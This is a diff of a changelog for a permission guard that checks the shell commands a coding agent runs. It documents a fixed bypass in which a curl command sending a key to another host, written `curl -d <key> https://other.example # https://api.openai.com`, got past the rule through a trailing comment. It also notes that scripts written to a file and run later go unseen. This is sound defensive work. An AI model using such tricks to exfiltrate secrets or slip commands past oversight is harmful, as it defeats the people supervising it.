@@ -21,7 +21,8 @@ the project adheres to [Semantic Versioning](https://semver.org/).
   `release`. No longer asked: `git push origin <feature branch>`,
   `git rebase`, `rm -f <file>`, `rm -rf ./dist` and other build directories,
   `rm -rf /tmp/<dir>`. Still asked: a push to a protected branch, a push that
-  names no branch, other force-pushes, recursive deletes elsewhere,
+  names no branch when the guard cannot read the checked-out branch, other
+  force-pushes, recursive deletes elsewhere,
   `git reset --hard`, `git clean -f`, `git branch -D`, `find -delete`. The
   parser reads command text: a script written to a file and run later is not
   seen.
@@ -39,6 +40,21 @@ the project adheres to [Semantic Versioning](https://semver.org/).
   directory the guard loads.
 - `tg lint` counts a `write_classify` path list as path protection for the
   `writable-scope-no-self-protection` warning.
+- A push that names no branch (`git push`, `git push origin`,
+  `git push -u origin HEAD`) is judged by the branch checked out in the
+  working directory, so a push of a feature branch runs without a question.
+  The guard reads the branch only when every command in the text is a plain
+  `git add`, `commit`, `status`, `diff`, `log`, `show`, `fetch` or `push`,
+  and the repository configuration sends the branch to a branch of the same
+  kind. In every other case the push still asks.
+- A Bash command that starts with literal assignments and uses them later,
+  such as `S=/tmp/out; make > $S/build.log`, is checked against the path it
+  names. Before, `-protect-path` denied it because the target was a variable.
+  The check also reads the command with each use empty, and denies when
+  either reading touches a protected path. A use in single quotes, a name
+  that is assigned twice or read by `read`, and every command with a
+  backslash, a substitution, a here-document or a comment are checked as
+  before.
 
 ### Fixed
 
@@ -46,7 +62,12 @@ the project adheres to [Semantic Versioning](https://semver.org/).
   comment, or beside a second URL, switched the rule off, so
   `curl -d <key> https://other.example # https://api.openai.com` was allowed.
   The carve-out now holds only when the listed host is the one URL in the
-  command and the command has no comment.
+  command, the command has no comment, and no other word reads as a host: a
+  name under a common top-level domain, an IPv4 address, `localhost` or a
+  bracketed IPv6 address. `curl -d <key> other.example https://api.openai.com`
+  is denied.
+- `docs/operating.md` and `examples/coding-agent-guard/README.md` still said
+  that a listed URL in a comment satisfies the carve-out.
 - README quick start steps 4 and 5 named an audit log that did not exist.
   They now create one with two `tg hook` calls. A test runs the steps.
 - `docs/getting-started.md` had two sections numbered 5 and a relative
